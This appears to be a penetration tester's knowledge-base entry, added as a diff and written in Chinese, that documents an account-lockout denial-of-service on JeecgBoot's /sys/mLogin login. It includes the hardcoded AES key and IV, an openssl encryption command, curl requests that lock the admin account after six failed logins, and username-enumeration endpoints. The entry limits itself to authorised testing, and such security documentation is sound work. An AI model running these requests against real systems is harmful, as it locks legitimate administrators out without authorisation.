@@ -1,0 +1,63 @@
+# JeecgBoot /sys/mLogin 账号级失败计数 → 匿名锁定管理员（账号锁定型 DoS）
+
+## 适用 / 前置条件
+- JeecgBoot 3.x（Spring Boot + Shiro/JwtFilter），后台登录口暴露在公网
+- 真实 API 前缀：`GET /_app.config.js` 的 `VITE_GLOB_API_URL`（本例 `/jeecgboot`；猜 `/jeecg-boot` 会命中 SPA 兜底 200/HTML，属典型假阳性）
+- 零凭据：不需要 Cookie / token / 验证码
+- 已知管理员用户名（`admin` 通常可直接猜；也可用同站 `/sys/mLogin`、`/advert/custom/counterLogin`、`/sys/user/checkOnlyUser` 的用户名存在性 oracle 零凭据确认）
+- password 加密口径：从本站前端 `cipher.js` 或 `GET $P/sys/getEncryptedString` 取
+  `AES-128-CBC / PKCS7 / base64`，key=`1234567890adbcde`，iv=`1234567890hjlkew`（单实例固定，换部署必须重取，不要抄死值）
+  实测明文形态对「口令对/错」的判别与密文一致，但密文形态与前端真实行为一致，优先用密文
+
+## 加密口径自检（排除「形态用错 → 假阴性」）
+```bash
+printf '123456' | openssl enc -aes-128-cbc \
+  -K 31323334353637383930616462636465 \
+  -iv 31323334353637383930686a6c6b6577 -base64 -A
+# → 4SdS37appticEtjyQ2ZAfA==   与前端 AES("123456") 逐字一致
+```
+
+## 复现步骤（关键：必须同一 username 连续计数）
+```bash
+H='https://<host>'; P='/jeecgboot'
+
+# ── 第 1 次错误口令（基线）
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"<AES(admin123)>"}' "$H$P/sys/mLogin"
+# → HTTP 200  Content-Length: 105
+#   {"code":500,"message":"用户名或密码错误","result":null,"success":false,"timestamp":...}
+
+# ── 第 2–5 次（间隔 ≥1.5s，错误口令可换 admin888 / jeecg123 / Admin@123 等，但 username 必须保持 admin）
+# → 仍 200 / 105B；body 归一化（timestamp 置 0）后 md5 逐字节同档
+
+# ── 第 6 次错误口令 → 触发账号级锁定
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"<AES(admin888)>"}' "$H$P/sys/mLogin"
+# → HTTP 200  Content-Length: 149
+#   {"code":500,"message":"该用户登录失败次数过多，请于10分钟后再次登录！","result":null,"success":false,"timestamp":...}
+#   响应头：无 Retry-After、无 Set-Cookie、无 x-access-token
+```
+
+## 判据（缺一不可）
+1. 前 5 发恒为 `200 / 105B`「用户名或密码错误」，归一化 md5 全同 → 有真实失败计数但未达阈值；
+2. 第 6 发变为 `200 / 149B`「该用户登录失败次数过多，请于10分钟后再次登录！」→ 账号级锁定真实触发（长度与文案是唯一偏离基线的信号）；
+3. 全程无验证码、无 token、无 429、无 `Retry-After`；
+4. 锁定时长以服务端文案为准（10 分钟），不要自己推断其他时长。
+
+## 影响边界（如实，不放大）
+**已证**：① 失败计数按 `username` 维度记；② 单 IP 连续 5 次错误口令即可触发（第 6 发命中）；③ 触发不需要验证码 / token / 任何凭据；④ 锁定期间该账号无法登录（服务端明确提示 10 分钟）。
+**未证**：① 是否另按 IP 计数、窗口是固定还是滑动、解锁后计数是否清零；② 是否能跨 IP 反复延长锁定；③ 是否存在兜底解锁通道（其他账号 / SSO / 后台解封接口）。
+**定级 low**：纯可用性影响、时限短（10 分钟）、需针对已知账号定向触发，不涉及数据面与控制面。
+
+## 常见误判（本条最值钱的部分）
+- **「无锁定」是错的**：每次只发 5–7 发，且分散在不同叶 / 不同 body 形态 / 不同观测窗口，会得到「无锁定」的错误结论。只有「同一 username 连续 ≥6 次」才看得到 149B 锁定文案；≤5 次恒 105B，看起来完全无防护。
+- 前缀猜错（`/jeecg-boot`）→ 200 + HTML SPA 兜底，误判接口存在；
+- password 不按 AES 加密 → 仍能分辨用户存在性，但会漏掉与前端一致的加密分支；
+- 走平台 mitm 代理 → 响应改写或时序抖动，必须 `--noproxy '*'` / `ProxyHandler({})` 直连；
+- 换账号打不会触发（计数按 username，不共享）；
+- 把「账号存在」与「账号被锁」混为一谈：105B 与 149B 是两个不同状态，必须先做基线。
+
+## 红线 / 使用边界
+- 命中锁定文案后**立即停手**，不做二次触发、不换 IP 反复延长；
+- 仅用于授权验证，不做批量锁号 / 字典撞库；
+- 同站其他结论可参考姊妹条目 kb#29208（验证码缺失 + 用户名枚举），但其「无锁定」结论已被本条订正。
